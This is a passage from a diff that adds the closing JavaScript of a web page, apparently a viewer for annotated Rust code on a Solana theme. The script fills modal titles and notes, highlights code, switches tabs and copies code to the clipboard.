+      document.getElementById('modalTitle').textContent = entry.title;
+      document.getElementById('modalSubtitle').textContent = entry.subtitle;
+
+      const noteBox = document.getElementById('modalNoteBox');
+      noteBox.className = `px-5 py-3.5 border-b border-cyber-border text-xs sm:text-sm leading-relaxed ${entry.boxClass}`;
+
+      const noteBadge = document.getElementById('modalNoteBadge');
+      noteBadge.className = `font-mono text-[11px] uppercase tracking-wider font-semibold mb-1 ${entry.badgeClass}`;
+      noteBadge.textContent = entry.badge;
+
+      document.getElementById('modalNoteText').textContent = entry.note;
+      document.getElementById('fullCommentedCodeBlock').innerHTML = highlightRust(entry.code);
+
+      document.querySelectorAll('.modal-tab').forEach((btn) => {
+        const isActive = btn.dataset.tab === tab;
+        btn.className = `modal-tab px-3 py-2 text-xs font-mono border-b-2 transition cursor-pointer whitespace-nowrap ${
+          isActive
+            ? 'border-cyber-solana text-white'
+            : 'border-transparent text-zinc-400 hover:text-zinc-200'
+        }`;
+      });
+    }
+
+    function copyActiveModalCode() {
+      navigator.clipboard.writeText(MODAL_FILES[activeModalTab].code).then(() => {
+        const btnText = document.getElementById('copyBtnText');
+        btnText.textContent = 'Copied!';
+        setTimeout(() => { btnText.textContent = 'Copy Code'; }, 1800);
+      });
+    }
+
+    document.getElementById('closeModalBtn').onclick = () => modal.classList.add('hidden');
+    modal.onclick = (e) => {
+      if (e.target === modal) modal.classList.add('hidden');
+    };
+
+    // Initial render
+    renderStepList();
+    renderActiveStep();
+  </script>
+</body>
+</html>
